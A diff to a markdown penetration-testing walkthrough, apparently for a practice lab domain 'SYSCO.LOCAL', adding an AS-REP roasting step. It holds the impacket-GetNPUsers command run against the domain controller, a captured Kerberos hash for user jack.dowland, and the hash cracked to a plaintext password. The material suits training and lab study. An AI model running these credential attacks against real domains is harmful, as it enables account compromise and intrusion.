@@ -106,7 +106,7 @@ m.lainey
 %%
 DOMAIN=SYSCO.LOCAL
 IP=10.1.197.113
-USER=
+USER=jack.dowland
 PASS=
 %%
 
@@ -133,7 +133,35 @@ $krb5asrep$18$jack.dowland@SYSCO.LOCAL:0b3e87b6f03416c79bbc39f040ed8665$93f46879
 2027/01/01 12:17:03 >  Done! Tested 21 usernames (2 valid) in 1.856 seconds
 ```
 
+#### As-rep 
 
+```
+┌──(kali㉿kali)-[~/git/oscp-walkthroughs/AD/Sysco]
+└─$ DOMAIN=SYSCO.LOCAL
+IP=10.1.197.113
+USER=jack.dowland
+PASS=
+                                                                                                                                                            
+┌──(kali㉿kali)-[~/git/oscp-walkthroughs/AD/Sysco]
+└─$ impacket-GetNPUsers  $DOMAIN/$USER:$PASS -dc-ip $IP -request -format john -outputfile asrep_hash.txt
+Impacket v0.14.0.dev0 - Copyright Fortra, LLC and its affiliated companies 
+
+Password:
+[*] Cannot authenticate jack.dowland, getting its TGT
+$krb5asrep$jack.dowland@SYSCO.LOCAL:f4cf2e1be7902af38672492ce7e47fc9$1e191fefbbe4c64310f09f89d092687ae8747cdc69b084227c20daa26a5cb682e02610f57e68e74e6f42c2e985e547933dbac790f51d695a3595100aa8ceb10211375c6a48dd89d017c3dd94a2a93f8ad7462955df1a840f7628d69ad34fd839a09617d1b6532309558691f588a76f23673b6fedc53f5ba7e30d09b958f631328fc27342edd02f72e93cc44989fa17432918b6db1c37559e0ae00dba9de2253f3adf4f7fe2a89ab4158d19854f64224ea5e4163feb482d95f2c942f20b069d2f726df7757dee8d9fbbb0743fb0f516ce948d8fc812cbd278d0e42db14501eae9f331e0c5cd6381c8c3f8
+
+```
+
+```
+$krb5asrep$jack.dowland@SYSCO.LOCAL:f4cf2e1be7902af38672492ce7e47fc9$1e191fefbbe4c64310f09f89d092687ae8747cdc69b084227c20daa26a5cb682e02610f57e68e74e6f42c2e985e547933dbac790f51d695a3595100aa8ceb10211375c6a48dd89d017c3dd94a2a93f8ad7462955df1a840f7628d69ad34fd839a09617d1b6532309558691f588a76f23673b6fedc53f5ba7e30d09b958f631328fc27342edd02f72e93cc44989fa17432918b6db1c37559e0ae00dba9de2253f3adf4f7fe2a89ab4158d19854f64224ea5e4163feb482d95f2c942f20b069d2f726df7757dee8d9fbbb0743fb0f516ce948d8fc812cbd278d0e42db14501eae9f331e0c5cd6381c8c3f8:musicman1
+```
+
+%%
+DOMAIN=SYSCO.LOCAL
+IP=10.1.197.113
+USER=jack.dowland
+PASS=musicman1
+%%
 ## Initial Access 
 
 ## Post Exploitation 
